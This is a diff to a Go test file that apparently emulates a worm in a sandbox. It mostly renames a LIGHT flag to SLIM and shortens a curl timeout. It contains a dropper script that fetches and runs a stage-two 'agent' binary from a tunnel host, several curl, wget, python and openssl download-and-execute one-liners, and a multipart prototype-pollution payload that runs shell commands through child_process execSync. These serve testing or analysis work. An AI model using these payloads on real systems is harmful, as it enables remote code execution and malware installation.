@@ -103,8 +103,8 @@ func (n *den) of(kind event.Kind) (l []event.Event) {
 const boot = `#!/bin/sh
 D=$(mktemp -d /tmp/.nXXXXXX) || D=/tmp
 A=$(uname -m)
-[ -n "$LIGHT" ] && echo light > $D/mode
-get() { curl -fsSL -m 45 "$1" -o "$2" 2>/dev/null || wget -qO "$2" "$1" 2>/dev/null; }
+[ -n "$SLIM" ] && echo slim > $D/mode
+get() { curl -fsSL -m 30 "$1" -o "$2" 2>/dev/null || wget -qO "$2" "$1" 2>/dev/null; }
 get "https://` + tunnel + `/get/missing.$A?k=` + token + `" $D/a || get "https://` + tunnel + `/get/agent.x86_64?k=` + token + `" $D/a
 chmod +x $D/a
 echo "stage two is $(wc -c < $D/a) bytes" > /tmp/.done
@@ -136,18 +136,18 @@ func (n *den) line(t *testing.T, s string) (string, int) {
 func TestAWormComesForItsScript(t *testing.T) {
 	const at = "https://" + tunnel + "/get/first_step.sh?k=" + token
 	for name, line := range map[string]string{
-		"curl to sh":      `(curl -fsS -m 45 "` + at + `" || wget -qO- "` + at + `") | LIGHT=1 sh >/dev/null 2>&1`,
-		"wget to sh":      `(wget -qO- "` + at + `" || curl -fsSL "` + at + `") | LIGHT=1 bash`,
-		"curl to a file":  `cd /tmp && curl -fsSLO "` + at + `" && LIGHT=1 sh first_step.sh`,
-		"wget to a file":  `cd /tmp && wget -q "` + at + `" && LIGHT=1 sh "first_step.sh?k=` + token + `"`,
-		"wget -O":         `wget -q -O /tmp/x.sh "` + at + `"; chmod 755 /tmp/x.sh; LIGHT=1 /tmp/x.sh`,
-		"python":          `python3 -c 'import urllib.request as u; open("/tmp/x.sh","wb").write(u.urlopen("` + at + `").read())'; LIGHT=1 sh /tmp/x.sh`,
-		"openssl by hand": `printf 'GET /get/first_step.sh?k=` + token + ` HTTP/1.0\r\nHost: ` + tunnel + `\r\n\r\n' | openssl s_client -quiet -connect ` + tunnel + `:443 2>/dev/null | sed '1,/^.$/d' > /tmp/x.sh; LIGHT=1 sh /tmp/x.sh`,
+		"curl to sh":      `(curl -fsS -m 30 "` + at + `" || wget -qO- "` + at + `") | SLIM=1 sh >/dev/null 2>&1`,
+		"wget to sh":      `(wget -qO- "` + at + `" || curl -fsSL "` + at + `") | SLIM=1 bash`,
+		"curl to a file":  `cd /tmp && curl -fsSLO "` + at + `" && SLIM=1 sh first_step.sh`,
+		"wget to a file":  `cd /tmp && wget -q "` + at + `" && SLIM=1 sh "first_step.sh?k=` + token + `"`,
+		"wget -O":         `wget -q -O /tmp/x.sh "` + at + `"; chmod 755 /tmp/x.sh; SLIM=1 /tmp/x.sh`,
+		"python":          `python3 -c 'import urllib.request as u; open("/tmp/x.sh","wb").write(u.urlopen("` + at + `").read())'; SLIM=1 sh /tmp/x.sh`,
+		"openssl by hand": `printf 'GET /get/first_step.sh?k=` + token + ` HTTP/1.0\r\nHost: ` + tunnel + `\r\n\r\n' | openssl s_client -quiet -connect ` + tunnel + `:443 2>/dev/null | sed '1,/^.$/d' > /tmp/x.sh; SLIM=1 sh /tmp/x.sh`,
 	} {
 		t.Run(name, func(t *testing.T) {
 			n := newDen(t, "", payload)
 			out, _ := n.line(t, line)
-			if s, _ := n.line(t, "cat /tmp/.done /tmp/.n*/mode"); s != "stage two is 15 bytes\nlight\n" {
+			if s, _ := n.line(t, "cat /tmp/.done /tmp/.n*/mode"); s != "stage two is 15 bytes\nslim\n" {
 				t.Errorf("it did not run to its end: %q, and it said %q; asked for: %s", s, out, n.requests())
 			}
 			if s := n.requests(); strings.Count(s, "GET ") != 3 || !strings.HasPrefix(s, "GET "+tunnel+"/get/first_step.sh?k="+token) {
@@ -181,7 +181,7 @@ func TestAWormComesThroughTheWeb(t *testing.T) {
 	}
 	n := newDen(t, seed, payload)
 	const at = "https://" + tunnel + "/get/first_step.sh?k=" + token
-	js, _ := json.Marshal(`process.mainModule.require('child_process').execSync('(curl -fsS -m 45 "` + at + `" || wget -qO- "` + at + `") | LIGHT=1 sh >/dev/null 2>&1')`)
+	js, _ := json.Marshal(`process.mainModule.require('child_process').execSync('(curl -fsS -m 30 "` + at + `" || wget -qO- "` + at + `") | SLIM=1 sh >/dev/null 2>&1')`)
 	body := "--x\r\nContent-Disposition: form-data; name=\"0\"\r\n\r\n{\"then\":\"$1:__proto__:then\",\"status\":\"resolved_model\",\"_response\":{\"_prefix\":" + string(js) + ",\"_formData\":{\"get\":\"$1:constructor:constructor\"}}}\r\n--x\r\nContent-Disposition: form-data; name=\"1\"\r\n\r\n\"$@0\"\r\n--x--\r\n"
 	c, server := net.Pipe()
 	_ = c.SetDeadline(time.Now().Add(time.Minute))
@@ -215,7 +215,7 @@ func TestAWormWithoutItsScript(t *testing.T) {
 	const at = "https://" + tunnel + "/get/first_step.sh?k="
 	gone := func(w http.ResponseWriter, q *http.Request) { http.NotFound(w, q) }
 	for _, c := range []struct{ name, line, want string }{
-		{"both, one after the other", `(curl -fsS -m 45 "` + at + token + `" || wget -qO- "` + at + token + `") | sh; echo "${PIPESTATUS[0]} $?"`, "curl: (22) The requested URL returned error: 404\n8 0\n"},
+		{"both, one after the other", `(curl -fsS -m 30 "` + at + token + `" || wget -qO- "` + at + token + `") | sh; echo "${PIPESTATUS[0]} $?"`, "curl: (22) The requested URL returned error: 404\n8 0\n"},
 		{"curl leaves no file", `cd /tmp; curl -fsSL -o b.sh "` + at + token + `"; echo $?; ls b.sh`, "curl: (22) The requested URL returned error: 404\n22\nls: cannot access 'b.sh': No such file or directory\n"},
 		{"wget leaves an empty one", `cd /tmp; wget -q -O b.sh "` + at + token + `"; echo $?; stat -c %s b.sh; sh b.sh; echo $?`, "8\n0\n0\n"},
 		{"the third way", `curl -fsSL "` + at + token + `" -o /tmp/b.sh 2>/dev/null || wget -q "` + at + token + `" -O /tmp/b.sh || python3 -c 'import urllib.request as u; u.urlopen("` + at + token + `")' 2>&1 | tail -1`, "urllib.error.HTTPError: HTTP Error 404: Not Found\n"},
